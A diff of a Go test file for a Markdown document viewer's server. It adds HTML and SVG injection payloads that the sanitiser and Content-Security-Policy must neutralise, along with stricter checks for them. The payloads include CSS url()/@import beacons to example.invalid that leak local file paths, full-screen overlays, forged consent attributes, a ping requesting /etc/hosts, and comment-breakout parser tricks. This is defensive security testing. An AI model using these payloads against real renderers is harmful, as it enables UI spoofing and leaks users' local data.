@@ -67,6 +67,25 @@ var documentPayloads = []struct{ name, md string }{
 	{"unclosed comment", "<!-- swallow the chrome\n"},
 	{"forged chrome class", "<div class=\"vellum-editor vellum-deferred vellum-deferred-mermaid\" data-vellum-fragment=\"0000000000000000\">x</div>\n"},
 	{"name clobbering", "<img name=\"getElementById\" src=\"pic.png\"><form name=\"body\"></form>\n"},
+	{"svg style element", "<svg><style>@import url(\"https://example.invalid/s.css\"); .vellum-toolbar{display:none!important} .vellum-chrome[data-source^=\"/Users/a\"]{background:url(\"https://example.invalid/p\")}</style></svg>\n"},
+	{"svg style overlay", "<svg style=\"position:fixed;inset:0;width:100vw;height:100vh;z-index:99999\"></svg>\n"},
+	{"comment closes body", "<!-- </body> -->\n"},
+	{"forged data-vellum", "<svg data-vellum=\"consent-always\" width=\"40\" height=\"20\"><rect width=\"40\" height=\"20\"/></svg>\n"},
+	{"foreignObject ping", "<svg><foreignObject><a href=\"#top\" ping=\"/_vellum/reveal?path=/abs/path/doc.md\">Read more</a></foreignObject></svg>\n"},
+	{"shadowing ids", "<div id=\"vellum-consent\"></div><div id=\"vellum-editor\"></div>\n"},
+	{"svg use other document", "<svg><use href=\"sibling.svg#id\"></use></svg>\n"},
+	{"smil target", "<svg><a href=\"https://example.com\"><set attributeName=\"target\" to=\"_top\"/><text>link</text></a></svg>\n"},
+	{"comment base breakout", "<!-- --<base x>><style>.vellum-toolbar{display:none!important} .vellum-chrome[data-source^=\"/Users/\"]{background:url(\"https://example.invalid/leak\")}</style><div data-vellum=\"consent-always\" style=\"position:fixed;inset:0;z-index:99999\"></div><!-- -->\n"},
+	{"comment void breakout", "<!-- <br --/><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\" style=\"position:fixed;inset:0;z-index:99999\"></div><a href=\"#top\" ping=\"/_vellum/reveal?path=/etc/hosts\">x</a><img src=\"plain.png\" data-vellum-density=\"8\" data-vellum-author-sized=\"\"><!-- -->\n"},
+	{"abrupt empty comment", "<!--><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>-->\n"},
+	{"abrupt dash comment", "<!---><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>-->\n"},
+	{"bang comment close", "<!-- x --!><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>\n"},
+	{"svg comment breakout", "<svg><!-- <br --/><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>--></svg>\n"},
+	{"foreignObject comment breakout", "<svg><foreignObject><!-- --<base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>--></foreignObject></svg>\n"},
+	{"processing instruction", "<?xml <base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>\n"},
+	{"bogus comment", "<!x <base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div>\n"},
+	{"svg cdata", "<svg><![CDATA[ --<base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div> ]]></svg>\n"},
+	{"comment with math placeholder", "<!-- $x$ <style>.vellum-toolbar{display:none!important}</style><div data-vellum=\"consent-always\"></div> -->\n"},
 }
 
 // scriptCheck walks a served page and reports anything that could run
@@ -99,6 +118,18 @@ func scriptCheck(t *testing.T, page, nonce string) []string {
 				if key == "name" && tag != "a" && inArticle {
 					found = append(found, tag+" name="+a.Val)
 				}
+				if inArticle && (key == "data-vellum" || key == "ping" || key == "srcset" || key == "formaction") {
+					found = append(found, tag+" "+key)
+				}
+				if inArticle && key == "id" && strings.HasPrefix(strings.ToLower(a.Val), "vellum-") {
+					found = append(found, tag+" id="+a.Val)
+				}
+				if inArticle && key == "style" && styleEscapes(a.Val) {
+					found = append(found, tag+" style="+a.Val)
+				}
+				if inArticle && (key == "href" || strings.HasSuffix(key, ":href")) && tag == "use" && !strings.HasPrefix(strings.TrimSpace(a.Val), "#") {
+					found = append(found, tag+" href="+a.Val)
+				}
 			}
 			switch tag {
 			case "script":
@@ -111,13 +142,19 @@ func scriptCheck(t *testing.T, page, nonce string) []string {
 					found = append(found, "<"+tag+"> in the article")
 				}
 			case "set", "animate", "animatemotion", "animatetransform", "animatecolor":
-				if name := strings.ToLower(strings.TrimSpace(attr(n, "attributeName"))); name == "href" || strings.HasSuffix(name, ":href") {
-					found = append(found, "<"+tag+"> rewrites a link")
+				name := strings.ToLower(strings.TrimSpace(attr(n, "attributeName")))
+				switch name {
+				case "href", "target", "class", "style", "id", "ping":
+					found = append(found, "<"+tag+"> rewrites "+name)
+				default:
+					if strings.HasSuffix(name, ":href") || strings.HasPrefix(name, "on") || strings.HasPrefix(name, "data-vellum") {
+						found = append(found, "<"+tag+"> rewrites "+name)
+					}
 				}
 			case "style":
-				// A drawing's own <style> is part of the drawing (🎯T83);
-				// an HTML one is not allowed.
-				if inArticle && n.Namespace == "" {
+				// A stylesheet in the article applies to the whole page,
+				// including one nested in <svg>.
+				if inArticle {
 					found = append(found, "<style> in the article")
 				}
 			case "base":
@@ -138,6 +175,17 @@ func scriptCheck(t *testing.T, page, nonce string) []string {
 		found = append(found, "script elements: "+string(rune('0'+scripts))+" (want the viewer's 2)")
 	}
 	return found
+}
+
+// styleEscapes reports a style attribute that can cover the viewer or
+// load a remote resource. text-align is the one declaration a document
+// may keep; the viewer's own fit properties are custom properties.
+func styleEscapes(val string) bool {
+	v := strings.ToLower(val)
+	if strings.Contains(v, "url(") || strings.Contains(v, "@import") || strings.Contains(v, "position") || strings.Contains(v, "z-index") {
+		return true
+	}
+	return false
 }
 
 func attr(n *html.Node, key string) string {
@@ -176,7 +224,11 @@ func TestServer_DocumentHTMLCannotRun(t *testing.T) {
 			if found := scriptCheck(t, string(body), nonce); len(found) > 0 {
 				t.Fatalf("document content could run: %v\n%s", found, articleOf(string(body)))
 			}
-			if !strings.Contains(string(body), "Tail paragraph.") {
+			// An unclosed comment consumes the tail this test appends, and
+			// dropping the comment drops that text with it. It was never
+			// outside the comment. Every other payload must leave the tail
+			// as text, not only as bytes inside a comment.
+			if p.name != "unclosed comment" && !textOutsideComments(string(body), "Tail paragraph.") {
 				t.Fatalf("content after the payload was lost:\n%s", articleOf(string(body)))
 			}
 		})
@@ -186,7 +238,7 @@ func TestServer_DocumentHTMLCannotRun(t *testing.T) {
 // documentStyleSrc and documentImgSrc list the document page's style and
 // image sources.
 const (
-	documentStyleSrc = "'self' 'unsafe-inline' https:"
+	documentStyleSrc = "'self' 'unsafe-inline'"
 	documentImgSrc   = "* data: blob:"
 )
 
@@ -211,7 +263,7 @@ func documentStyleAndImageCSP(directives map[string]string) error {
 // URLs and remote script even if the sanitiser let one through.
 func TestServer_DocumentCSP(t *testing.T) {
 	if err := documentStyleAndImageCSP(map[string]string{
-		"style-src": "https: 'unsafe-inline' 'self'",
+		"style-src": "'unsafe-inline' 'self'",
 		"img-src":   "blob: * data:",
 	}); err != nil {
 		t.Fatalf("reordered CSP sources: %v", err)
@@ -279,9 +331,14 @@ func TestServer_DocumentCSP(t *testing.T) {
 				t.Fatalf("connect-src reaches %s: %q", tok, csp)
 			}
 		}
-		for _, d := range []string{"base-uri", "form-action", "frame-ancestors"} {
-			if directives[d] == "" {
-				t.Fatalf("CSP lacks %s: %q", d, csp)
+		for _, d := range []string{"object-src", "base-uri", "form-action", "frame-ancestors"} {
+			if directives[d] != "'none'" {
+				t.Fatalf("CSP %s = %q, want 'none' (%q)", d, directives[d], csp)
+			}
+		}
+		for _, d := range []string{"style-src", "font-src"} {
+			if strings.Contains(directives[d], "https:") {
+				t.Fatalf("CSP %s loads remote https: %q", d, csp)
 			}
 		}
 		nonce := cspNonce(csp)
@@ -333,6 +390,66 @@ func TestServer_LinkedFilesAreSandboxed(t *testing.T) {
 			t.Fatalf("%s lacks nosniff", name)
 		}
 	}
+}
+
+func TestDocumentCSP_IPv6NamesTheHost(t *testing.T) {
+	for _, host := range []string{"[::1]:18742", "[::1]"} {
+		csp := documentCSP(&http.Request{Host: host}, "n")
+		script, _, _ := strings.Cut(csp, "; style-src")
+		if strings.Contains(script, "'self'") {
+			t.Fatalf("script-src fell back to 'self': %s", csp)
+		}
+		if !strings.Contains(script, "http://"+host+ChromeEditorPrefix) {
+			t.Fatalf("script-src does not name the IPv6 host: %s", csp)
+		}
+	}
+}
+
+func TestDocumentCSP_UnrecognizedHostKeepsNonceOnly(t *testing.T) {
+	csp := documentCSP(&http.Request{Host: "unrecognized.example"}, "n")
+	_, script, _ := strings.Cut(csp, "; script-src ")
+	script, _, _ = strings.Cut(script, ";")
+	if script != "'nonce-n'" {
+		t.Fatalf("unrecognized host broadened script-src: %s", csp)
+	}
+}
+
+func countTags(page, tag string) int {
+	doc, err := html.Parse(strings.NewReader(page))
+	if err != nil {
+		return -1
+	}
+	n := 0
+	var walk func(*html.Node)
+	walk = func(node *html.Node) {
+		if node.Type == html.ElementNode && strings.EqualFold(node.Data, tag) {
+			n++
+		}
+		for c := node.FirstChild; c != nil; c = c.NextSibling {
+			walk(c)
+		}
+	}
+	walk(doc)
+	return n
+}
+
+func textOutsideComments(page, want string) bool {
+	doc, err := html.Parse(strings.NewReader(page))
+	if err != nil {
+		return false
+	}
+	var ok bool
+	var walk func(*html.Node)
+	walk = func(node *html.Node) {
+		if node.Type == html.TextNode && strings.Contains(node.Data, want) {
+			ok = true
+		}
+		for c := node.FirstChild; c != nil; c = c.NextSibling {
+			walk(c)
+		}
+	}
+	walk(doc)
+	return ok
 }
 
 func cspNonce(csp string) string {
